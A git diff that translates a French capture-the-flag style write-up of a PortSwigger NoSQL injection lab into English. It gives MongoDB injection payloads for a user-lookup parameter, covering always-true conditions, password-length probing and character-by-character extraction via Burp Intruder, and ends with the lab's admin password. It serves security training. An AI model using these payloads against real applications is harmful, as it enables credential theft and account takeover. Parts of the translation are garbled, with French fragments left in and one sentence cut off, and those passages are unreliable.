@@ -1,25 +1,44 @@
 ---
+description: >-
+  Data Extraction via NoSQL Injection notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Data Extraction via NoSQL Injection
 
-# Extraction de données via une injection NoSQL
-
-### Exploiting NoSQL injection to extract data
+### Exploiting NoSQL Injection to Extract Data
 
 {% embed url="https://portswigger.net/web-security/nosql-injection/lab-nosql-injection-extract-data" %}
 
-**Contexte du laboratoire**
+**Lab Background**
 
-La fonctionnalité de recherche d’utilisateurs de ce laboratoire repose sur une base de données NoSQL **MongoDB**.\
-Elle est vulnérable à une **injection NoSQL**.
+The user search functionality of this lab is based on a database NoSQL **MongoDB**. \
+She is vulnerable to a ** NoSQL injection**.
 
-**Objectif :**\
-Extraire le mot de passe de l’utilisateur **administrator**, puis se connecter à son compte.
+** Target:**\
+Extract the user's password **administrator** and then log in to his account.
 
 Un compte valide est fourni :
 
-* **Identifiant :** `wiener`
-* **Mot de passe :** `peter`
+* **Identifier:** `wiener`
+* **Password:** `peter`
 
 ```bash
 csrf=9FxorVglwXv5ZCx4bSUi29Bge07i8pJP&username=wiener&password=peter
@@ -27,15 +46,15 @@ csrf=9FxorVglwXv5ZCx4bSUi29Bge07i8pJP&username=wiener&password=peter
 
 <figure><img src="../../.gitbook/assets/{BFE9184B-88F3-460E-9E42-78A187F7CAF2}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse du fonctionnement**
+**Operation analysis**
 
-Après connexion avec `wiener:peter`, on observe que la requête suivante est envoyée en arrière-plan :
+After connecting to `wiener:peter`, the following request is sent in the background:
 
 ```bash
 GET /user/lookup?user=
 ```
 
-Cette requête permet d’énumérer des informations sur les utilisateurs.
+This query lists information about users.
 
 * Exemple :
 
@@ -45,7 +64,7 @@ GET /user/lookup?user=administrator
 
 <figure><img src="../../.gitbook/assets/{0DC947EF-F057-41E8-BCDB-1B9B1290954B}.png" alt=""><figcaption></figcaption></figure>
 
-Le frontend affiche alors :
+The frontend then displays:
 
 ```bash
 Your username is: wiener (role: user)
@@ -53,7 +72,7 @@ Your username is: wiener (role: user)
 
 <figure><img src="../../.gitbook/assets/{81BAFA7D-4AB2-4B1C-9688-EB45B0598C3D}.png" alt=""><figcaption></figcaption></figure>
 
-**Détection de la vulnérabilité NoSQL**
+**Detection of vulnerability NoSQL**
 
 En injectant une simple apostrophe :
 
@@ -61,7 +80,7 @@ En injectant une simple apostrophe :
 administrator'
 ```
 
-Le serveur retourne une erreur :
+The server returns an error:
 
 ```terraform
 {
@@ -77,11 +96,11 @@ En revanche, en ajoutant une condition toujours vraie :
 administrator' || true ||'
 ```
 
-La requête est acceptée, ce qui confirme la présence d’une **injection NoSQL**.
+The request is accepted, confirming the presence of a ** NoSQL injection**.
 
-**Extraction de la longueur du mot de passe**
+**Extraction of password length**
 
-On utilise l’attribut `this.password.length` pour déterminer la taille du mot de passe.
+The `this.password.length` attribute is used to determine the password size.
 
 Exemple de test :
 
@@ -90,40 +109,40 @@ wiener' && this.password.length <40 ||'
 wiener' && this.password.length == 5 ||'
 ```
 
-Pour que cela fonctionne correctement, il est nécessaire **d’encoder les caractères `&&` en URL** :
+For this to work properly, it is necessary to **d
 
 ```bash
 wiener' %26%26 this.password.length == 5 ||'
 ```
 
-**Application à l’administrateur**
+** Application to Administrator**
 
 <figure><img src="../../.gitbook/assets/{173DC55C-8E48-41CB-937A-B2E25D67F63D}.png" alt=""><figcaption></figcaption></figure>
 
-En répétant la méthode avec l’utilisateur `administrator` :
+Repeating the method with the `administrator` user:
 
 ```bash
 administrator' && this.password.length == 8 ||'
 administrator' %26%26 this.password.length == 8 ||'
 ```
 
-La condition est validée, ce qui indique que le mot de passe de l’administrateur contient **8 caractères**.
+The condition is validated, indicating that the administrator's password contains **8 characters**.
 
 <figure><img src="../../.gitbook/assets/{A3D23C39-D0D2-44F3-A65E-F138177D7C5C}.png" alt=""><figcaption></figcaption></figure>
 
-**Extraction caractère par caractère**
+**Extract character by character**
 
-On filtre ensuite par position :
+Then filter by position:
 
 ```bash
 administrator' %26%26 this.password[0]=='X
 ```
 
-Cette requête est envoyée à **Intruder**.
+This request is sent to **Intruder**.
 
 <figure><img src="../../.gitbook/assets/{EF6F503B-6BCF-40F4-8E60-1FC47E633349}.png" alt=""><figcaption></figcaption></figure>
 
-### **Attaque avec Intruder**
+### ** Attack with Intruder**
 
 <figure><img src="../../.gitbook/assets/{E67B048A-B9E4-4000-A200-A4071FA859B2}.png" alt=""><figcaption></figcaption></figure>
 
@@ -131,17 +150,17 @@ Type d’attaque : **Cluster Bomb**
 
 <figure><img src="../../.gitbook/assets/{C116629F-4883-4FD2-8680-7420ECF9D89C}.png" alt=""><figcaption></figcaption></figure>
 
-Paramètres :
+Parameters:
 
-* Position du caractère : valeurs de `0` à `7`
+* Character position: `0` to `7` values
 
 <figure><img src="../../.gitbook/assets/{9229457B-E06D-4AF8-B3CB-D69AAAC36BA6}.png" alt=""><figcaption></figcaption></figure>
 
-* Caractères testés : alphabet (dictionnaire de lettres)
+* Tested characters: alphabet (letter dictionary)
 
 <figure><img src="../../.gitbook/assets/{88D2F94D-60E6-4A0E-8C2F-3F0C8057631C}.png" alt=""><figcaption></figcaption></figure>
 
-En analysant les réponses valides, on reconstitue le mot de passe.
+By analyzing valid answers, the password is restored.
 
 | number | lette |
 | ------ | ----- |
@@ -156,9 +175,9 @@ En analysant les réponses valides, on reconstitue le mot de passe.
 
 <figure><img src="../../.gitbook/assets/{A2E7C85B-2FB6-4C42-9CEB-37D71CCE24B3}.png" alt=""><figcaption></figcaption></figure>
 
-**Résultat final**
+**Final result**
 
-**Mot de passe de l’utilisateur administrator :**
+**Administrator user password:**
 
 `vxtrmezs`
 
